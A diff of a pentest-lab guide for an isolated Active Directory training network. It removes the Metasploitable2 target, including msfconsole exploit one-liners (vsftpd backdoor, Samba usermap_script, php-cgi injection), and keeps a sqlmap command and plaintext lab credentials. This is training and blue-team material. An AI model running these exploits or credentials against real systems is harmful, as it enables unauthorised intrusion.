@@ -32,12 +32,11 @@ Blue team: the [Detection Map](#detection-map) points each attack to the evidenc
 
 ### Network Map
 
-![Topology of the AD pentest lab: 11 VMs on the isolated network 172.28.128.0/24 (lab.local)](../diagrams/ad-pentest-topology.svg)
+![Topology of the AD pentest lab: 10 VMs on the isolated network 172.28.128.0/24 (lab.local)](../diagrams/ad-pentest-topology.svg)
 
 | Host | IP | OS | Role |
 |------|----|----|------|
 | kali | 172.28.128.10 | Kali Linux | Attacker |
-| metasploitable2 | 172.28.128.12 | Ubuntu 8.04 | Legacy vulnerable target |
 | juice-shop | 172.28.128.15 | Node.js | OWASP Juice Shop |
 | dc01 | 172.28.128.21 | Windows Server 2022 | Domain Controller |
 | db01 | 172.28.128.23 | Windows Server 2022 | SQL Server *(simulated)* |
@@ -74,7 +73,6 @@ Blue team: the [Detection Map](#detection-map) points each attack to the evidenc
 | alice.brown | GPOP@ss789! | Security Analyst |
 | sa (SQL) | SaAdmin123! | SQL Server SA |
 | root (Linux) | toor | Linux VMs |
-| msfadmin | msfadmin | Metasploitable2 |
 
 ---
 
@@ -210,7 +208,7 @@ sudo nmap -sU -p 53,137,138,161,389,445 172.28.128.0/24 -oN ~/lab/recon/udp.txt
 
 ### Expected Output
 
-Running hosts include `.10` (kali), `.12` (metasploitable2), `.15` (juice-shop), `.21` (dc01), `.23` (db01), `.25` (ca01-esc), `.30` (win10), `.60` (llm01), `.72` (linux01), `.73` (print01), and `.80` (cloud-pentest).
+Running hosts include `.10` (kali), `.15` (juice-shop), `.21` (dc01), `.23` (db01), `.25` (ca01-esc), `.30` (win10), `.60` (llm01), `.72` (linux01), `.73` (print01), and `.80` (cloud-pentest).
 
 ### SMB Reconnaissance
 
@@ -924,16 +922,6 @@ sqlmap -u "http://172.28.128.15/rest/products/search?q=test" \
   --output-dir=~/lab/web/sqlmap/
 ```
 
-### Metasploitable2
-
-```bash
-nmap -sV --script=vuln 172.28.128.12 -oN ~/lab/recon/metasploitable2_vulns.txt
-
-msfconsole -q -x "use exploit/unix/ftp/vsftpd_234_backdoor; set RHOSTS 172.28.128.12; run"
-msfconsole -q -x "use exploit/multi/samba/usermap_script; set RHOSTS 172.28.128.12; run"
-msfconsole -q -x "use exploit/multi/http/php_cgi_arg_injection; set RHOSTS 172.28.128.12; run"
-```
-
 ---
 
 ## 13. Post-Exploitation and Persistence
@@ -1120,7 +1108,6 @@ Every attack above leaves evidence. This table points each exercise to what it l
 | [IAM Privilege Escalation](#iam-privilege-escalation) | `AttachUserPolicy`, `CreateUser`, `CreateAccessKey` in the LocalStack log | [IAM Privilege Escalation (cloud-pentest VM)](../../../../../docs/guides/security/detection-and-blue-team.md#iam-privilege-escalation-cloud-pentest-vm) |
 | [LLM Security Testing](#11-llm-security-testing) | Blocked or flagged events in the llm-lab container log | [LLM Endpoint Abuse (llm01 VM)](../../../../../docs/guides/security/detection-and-blue-team.md#llm-endpoint-abuse-llm01-vm) |
 | [OWASP Juice Shop](#owasp-juice-shop) | Scanner user agents, 404 bursts, SQL syntax in `/rest/products/search` (access log) | [Web Application Attacks (juice-shop VM)](../../../../../docs/guides/security/detection-and-blue-team.md#web-application-attacks-juice-shop-vm) |
-| [Metasploitable2](#metasploitable2) | Connection to TCP 6200, shell metacharacters in Samba logs, `php-cgi` arguments | [Metasploitable2 Exploitation](../../../../../docs/guides/security/detection-and-blue-team.md#metasploitable2-exploitation) |
 | [Windows Credential Harvesting](#windows-credential-harvesting) | Access to `lsass.exe` (Sysmon 10) | [Credential Dumping (LSASS)](../../../../../docs/guides/security/detection-and-blue-team.md#credential-dumping-lsass) |
 | [Windows Persistence](#windows-persistence) | New scheduled task or Run key (4698, Sysmon 13) | [Scheduled Task Creation](../../../../../docs/guides/security/detection-and-blue-team.md#scheduled-task-creation) |
 | [Cloud Persistence](#cloud-persistence) | New IAM user, access key and policy in the LocalStack log | [IAM Privilege Escalation (cloud-pentest VM)](../../../../../docs/guides/security/detection-and-blue-team.md#iam-privilege-escalation-cloud-pentest-vm) |
